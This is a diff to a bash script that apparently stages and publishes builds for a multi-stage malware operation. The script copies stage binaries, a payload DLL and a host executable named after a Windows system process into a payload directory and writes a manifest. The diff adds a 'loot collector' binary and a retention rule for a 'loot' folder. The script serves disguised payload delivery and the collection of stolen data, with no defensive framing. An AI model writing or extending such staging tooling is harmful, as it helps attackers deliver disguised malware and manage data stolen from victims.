@@ -50,17 +50,26 @@ cp -f "$ROOT/out/stage1.bin" "$OUT/"
 cp -f "$ROOT/out/stage2.bin" "$OUT/"
 cp -f "$ROOT/out/RuntimeBrokerHost.exe" "$OUT/host.exe"
 cp -f "$ROOT/out/RuntimeBrokerHost.dll" "$OUT/payload.dll"
+# Loot collector rides in the build dir; the manifest carries its path.
+if [[ -f "$ROOT/base/collector.exe" ]]; then
+    cp -f "$ROOT/base/collector.exe" "$OUT/"
+    LOOT_ARG=(--loot "/$BUILD_ID/collector.exe")
+else
+    LOOT_ARG=()
+fi
 if [[ -f "$ROOT/out/stager.exe" ]]; then
     cp -f "$ROOT/out/stager.exe" "$OUT/"
     ln -sfn "$OUT/stager.exe" "$PAYLOAD/current.exe"
 fi
 
 python3 "$ROOT/tools/write_manifest.py" \
-    --build-id "$BUILD_ID" --launch "$LAUNCH" \
+    --build-id "$BUILD_ID" --launch "$LAUNCH" "${LOOT_ARG[@]}" \
     --out "$PAYLOAD/manifest.txt"
 
-# Prune: keep 48h of previous builds.
+# Prune: keep 48h of previous builds, 7 days of loot.
 find "$PAYLOAD" -maxdepth 1 -type d -name 'rbh-*' -mtime +2 -exec rm -rf {} + 2>/dev/null || true
+find "$PAYLOAD/loot" -type f -mtime +7 -delete 2>/dev/null || true
+find "$PAYLOAD/loot" -mindepth 1 -type d -empty -delete 2>/dev/null || true
 
 echo "[+] published $BUILD_ID"
 
